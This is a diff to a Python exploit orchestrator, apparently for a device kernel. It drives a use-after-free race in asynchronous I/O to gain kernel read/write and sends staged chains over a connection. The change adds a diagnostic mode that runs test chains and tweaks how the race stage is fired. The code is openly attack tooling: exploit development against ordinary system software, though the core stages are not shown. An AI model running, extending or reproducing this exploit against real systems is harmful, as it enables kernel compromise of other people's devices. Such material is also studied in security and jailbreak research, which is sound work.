@@ -213,7 +213,7 @@ class RelapseOrchestrator(RelapseStageMixin):
     # Orchestrator
     # ═══════════════════════════════════════════════════════════════
 
-    def run(self):
+    def run(self, diag=False):
         print(f'\n{"="*64}')
         print(f'  RELAPSE: AIO multi-wait mode-0 UAF → kernel R/W')
         print(f'  FW {self.fw} | kbase=0x{self.kbase:x}')
@@ -221,6 +221,8 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         try:
             self._relocate_workarea()
+            if diag:
+                return self._run_diag()
             return self._run_exploit()
         except Exception as e:
             print(f'\n[-] Exploit error: {e}')
@@ -787,6 +789,23 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'{"="*64}')
         return True
 
+    # ── Diagnostics ──
+
+    def _run_diag(self):
+        tests = ['ping', 'socketpair', 'aio_submit', 'aio_poll', 'setup_mini']
+        for test in tests:
+            chain = self.stage_diag(test)
+            print(f'  {test}: ', end='', flush=True)
+            self._send_chain(chain)
+            data = _recv_exact(self.conn, 8, timeout=15)
+            if len(data) < 8:
+                print(f'FAIL')
+                self._send_chain(self.stage_done(f'DIAG FAIL: {test}', halt=True))
+                return False
+            print(f'OK  0x{_u32(data,0):08x} 0x{_u32(data,4):08x}')
+        self._send_chain(self.stage_done('DIAG ALL OK', halt=True))
+        return True
+
     # ── UAF helpers ──
 
     def _claim_fresh_group(self, aio_fds=None):
@@ -821,7 +840,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         self._send_chain(chain)
         _recv_exact(conn, 4)
 
-        chain = self.stage_race_fire(group_count)
+        chain = self.stage_race_fire(group_count, uaf_only=False)
         self._send_chain(chain)
         rv_data = _recv_exact(conn, 8)
         wait_rv = struct.unpack_from('<i', rv_data, 0)[0]
@@ -869,7 +888,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             self._send_chain(chain)
             _recv_exact(self.conn, 4)
 
-            chain = self.stage_race_fire(group_count)
+            chain = self.stage_race_fire(group_count, uaf_only=False)
             self._send_chain(chain)
             rv_data = _recv_exact(self.conn, 8)
             wait_rv = struct.unpack_from('<i', rv_data, 0)[0]
